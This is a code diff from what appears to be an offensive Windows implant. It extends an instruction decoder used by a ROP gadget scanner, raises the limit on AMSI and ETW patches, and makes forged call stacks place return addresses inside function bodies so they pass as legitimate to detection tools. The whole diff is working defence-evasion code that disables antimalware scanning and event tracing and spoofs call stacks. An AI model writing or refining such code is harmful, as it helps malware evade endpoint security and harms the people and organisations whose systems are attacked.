@@ -399,6 +399,36 @@ static int DecodeInsnLen(const u8* p, usize avail) {
     if (i >= avail) return 0;
     op = p[i++];
 
+    /* VEX2 (C5 vex op), VEX3 (C4 vex1 vex2 op), EVEX (62 P0 P1 P2 op).
+     * In 64-bit mode these are never BOUND/other legacy encodings.
+     * Skip the prefix bytes, then decode modrm/sib/disp as usual.
+     * We do not decode the per-opcode immediate here; for the gadget
+     * scanner a 1-byte de-sync on a VEX insn with imm8 is harmless. */
+    if (op == 0xC5 || op == 0xC4 || op == 0x62) {
+        usize skip = (op == 0xC5) ? 1u : (op == 0xC4) ? 2u : 3u;
+        usize pos  = i + skip;  /* points at actual opcode */
+        u8 mr; int mod, rm;
+        if (pos + 1 > avail) return 0;
+        pos++;                  /* consume actual opcode  */
+        if (pos >= avail) return 0;
+        mr  = p[pos++];
+        mod = (mr >> 6) & 3;
+        rm  = mr & 7;
+        if (mod != 3) {
+            if (rm == 4) {
+                u8 sib;
+                if (pos >= avail) return 0;
+                sib = p[pos++];
+                if (mod == 0 && (sib & 7) == 5) pos += 4;
+            } else if (mod == 0 && rm == 5) {
+                pos += 4;
+            }
+            if      (mod == 1) pos += 1;
+            else if (mod == 2) pos += 4;
+        }
+        return (pos > avail) ? 0 : (int)pos;
+    }
+
     if (op == 0x0F) {
         u8 op2;
         if (i >= avail) return 0;
@@ -434,7 +464,7 @@ static int DecodeInsnLen(const u8* p, usize avail) {
         case 0x28: case 0x29: case 0x2A: case 0x2B:
         case 0x30: case 0x31: case 0x32: case 0x33:
         case 0x38: case 0x39: case 0x3A: case 0x3B:
-        case 0x62: case 0x63: has_modrm = 1; break;
+        case 0x63: has_modrm = 1; break;  /* MOVSXD; 0x62 is EVEX, handled above */
         case 0x69: has_modrm = 1; imm = opsize16 ? 2 : 4; break;
         case 0x6B: has_modrm = 1; imm = 1; break;
         case 0x68: imm = opsize16 ? 2 : 4; break;
@@ -470,7 +500,7 @@ static int DecodeInsnLen(const u8* p, usize avail) {
             imm = rexW ? 8 : (opsize16 ? 2 : 4); break;
         case 0xC2: imm = 2; break;
         case 0xC3: break;
-        case 0xC4: case 0xC5: return 0;
+        /* 0xC4/0xC5 are VEX prefixes in 64-bit mode, handled before the switch */
         case 0xC8: imm = 3; break;
         case 0xCA: imm = 2; break;
         case 0xCD: imm = 1; break;
@@ -1201,7 +1231,7 @@ static int IsSafeToExecute(void) {
 /* 13. AMSI / ETW - patched, then reverted                              */
 /* ================================================================== */
 
-#define MAX_PATCHES 4
+#define MAX_PATCHES 8
 
 typedef struct {
     ptr addr;
@@ -1456,7 +1486,14 @@ static int BuildFakeStack(FAKE_STACK* fs) {
         int j;
         if (i == 1 && raKernel32) ra = raKernel32;
         else if (i == 2 && raNtdll) ra = raNtdll;
-        else ra = PickPlausibleCodeAddr();
+        else {
+            /* Use an address inside the function body (after a call site),
+             * not the entry point: legitimate return addresses never point
+             * at function prologues. */
+            ptr fn  = PickPlausibleCodeAddr();
+            ptr mid = fn ? FindCallReturn(fn, 0xC0) : 0;
+            ra = mid ? mid : fn;
+        }
         q[0] = (u64)ra;
         q[1] = (i + 1 < FAKE_STACK_FRAMES)
              ? (u64)(frameBase + (usize)(i + 1) * FRAME_STRIDE)
